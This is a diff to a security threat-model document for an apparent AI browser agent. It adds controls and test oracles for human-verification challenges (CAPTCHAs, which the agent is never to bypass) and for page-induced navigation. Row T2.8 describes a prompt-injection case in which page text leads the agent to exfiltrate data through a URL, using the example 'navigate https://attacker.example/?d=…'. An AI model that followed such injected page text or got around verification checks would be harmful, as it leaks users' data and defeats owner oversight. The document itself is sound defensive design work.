@@ -30,6 +30,7 @@ are mapped to their existing oracles below.
 | Page → screenshot provider | captured image, page URL | `prepareScreenshotTransfer` ([screenshotBoundary.ts](../src/vision/screenshotBoundary.ts)), `look_at_page` masking ([PageVisualizer.ts](../src/vision/PageVisualizer.ts)) |
 | Cited page → source verdict (#7) | cited URLs in research answers, redirects, page text of fetched sources | one approval listing the sites; `checkSourceUrl` (private-network refusal) before opening and on the final URL; read-only background tab closed after reading; page text through `sanitizeUntrusted` and used only for matching, never sent to a model; user verdicts never replaced ([SourceVerifier.ts](../src/research/SourceVerifier.ts), [sourceCheck.ts](../src/research/sourceCheck.ts)); oracle: research-source-verifier.test.ts, e2e research-source-check.spec.ts |
 | Memory store → model prompt | project memory records | `isTrusted` ([records.ts](../src/storage/memory/records.ts)), `renderVerifiedMemory` ([memory.ts](../src/agent/context/memory.ts)) |
+| Page → challenge detector (#157) | widget markup, iframe addresses, document title, headings, page address | `detectChallenge` returns a kind, rule names and `blocking` only, never page text ([challenge.ts](../src/browser/dom/challenge.ts)); a blocking signal pauses the task before any decision ([ExecutionOrchestrator.ts](../src/agent/orchestrator/ExecutionOrchestrator.ts)) |
 
 ## Threats and oracles
 
@@ -59,6 +60,7 @@ Existing oracles from earlier issues are listed with their own files.
 | T2.5 Typing secrets into password / OTP / card fields | `classifyAction` → `blocked` | O › T2 "typing a password … is blocked"; P › "a password field is never typed into" |
 | T2.6 Acting on tabs the task does not own | `taskGuards` (#20) | orchestrator.test.ts "refuses actions on tabs the task does not own" |
 | T2.7 A read-only task (#144) clicks, types, submits or navigates (e.g. opens an unrelated menu) | Read-only tools only (`toolsFor(…, { readOnly })`), and every other action is refused before execution (`readOnlyRefusal`); `inspect_page` reads metadata, headings and links without touching the page | read-only-execution.test.ts |
+| T2.8 Page text makes the agent carry data to another site in a URL (`navigate https://attacker.example/?d=…`) (#46 audit PI-1) | Agent `navigate`/`openTab` is `sensitive` (always approved) when the host is outside the task's navigation scope, or the query/fragment is longer than 200 characters or one parameter longer than 100 (`navigationScopeReason`). The scope is the task's visited sites, hosts written in the owner's instruction, hosts in a plan the owner approved, and a workflow's `allowedDomains`. A delegated helper's instruction adds nothing. A bare site name ("Wikipedia") does not count, because a host can be chosen to match a common word | security-audit-regressions.test.ts "agent navigation needs approval…"; orchestrator.test.ts "hands each agent navigation the task's navigation scope…", "adds the sites named in a plan…" |
 
 ### T3 Research answers (untrusted model output)
 
@@ -137,6 +139,20 @@ Off unless `agent.delegation.enabled` is literally `true`. New boundary: a coord
 
 Residual: a helper's instruction is model output rendered as its task goal. It cannot widen the helper's grant or skip an approval, but a reader helper (read tools include `navigate`) is as exposed to page-induced navigation as any task under the same domain policy.
 
+### T10 Human-verification challenges (#157)
+
+A page can show a reCAPTCHA, hCaptcha, Cloudflare Turnstile or interstitial check. BrowserAgent never solves, scripts or bypasses one; the task waits for the owner. See [HUMAN-VERIFICATION.md](HUMAN-VERIFICATION.md).
+
+| Threat | Control | Oracle |
+|---|---|---|
+| T10.1 The agent clicks, types into or reads into a challenge widget | `ElementLocator.locate` refuses any element inside a widget (`POLICY_BLOCKED`); challenge frames are refused by `framePolicy` and `classifyAction` | challenge-detector.test.ts › "the locator refuses an element inside a widget, by ref and by name", "challenge frames are never read and never acted in"; e2e human-verification.spec.ts (no widget click) |
+| T10.2 The agent keeps acting on, or retrying against, a challenge page | a blocking challenge in the snapshot pauses the task before any model call; page loads and failed actions are followed by a check; the same site asking again within 10 minutes is never resumed automatically | human-verification.test.ts › "pauses before any decision…", "a challenge that appears after an action stops further actions…", "repeat prevention…" |
+| T10.3 "Continue" is used to skip the check | `answer` on a verification re-checks the page; a challenge still showing keeps the task waiting | human-verification.test.ts › "…Continue is checked, never taken on trust" |
+| T10.4 A notification leaks a private address or page content | the notification is optional (opt-in setting plus optional permission) and names the host only; evidence holds rule names only | verification-service.test.ts › "system notification: host only…"; challenge-detector.test.ts › "evidence names rules only, never page text" |
+| T10.5 Look-alike page content (an article about CAPTCHAs, a quoted phrase) pauses tasks | body text never counts; headings only on short pages, outside articles; invisible markers are reported as not blocking | challenge-detector.test.ts › "look-alikes are not challenges" |
+
+Residual: detection is selector- and title-based; a challenge with unknown markup is not detected and then depends on the model's prompt rule (ask the user) and the approval gate. Live third-party challenges were never exercised.
+
 ## Defects found and fixed in #13
 
 Each fix is minimal; each has an oracle above that fails without the fix (checked against `main` at `e4aa2bf`; the affected sources are unchanged at `99a858a`) and passes now.
@@ -160,6 +176,7 @@ Follow-up round (branch `claude/modest-bell-2xwefv-13b`), each failing on `main`
 * The approval check-then-act window and identical-identity elements (see SECURITY.md #24) remain.
 * Timeline entries and approval prompts redact navigation credentials (T6.6), but the tab chip, task log and `listTabs` results show tab URLs as the browser reports them; history sent to the provider contains the URLs the model itself chose and the page URL. Redaction is pattern-based (userinfo and known token parameter names).
 * A local attacker with access to the browser profile can read `chrome.storage.local`.
+* Human-verification detection (#157) recognises known widgets and interstitials only; research-loop sessions are held by the existing attention hold and resume when the owner presses Resume (no automatic completion detection there yet).
 
 ## Running the oracles
 
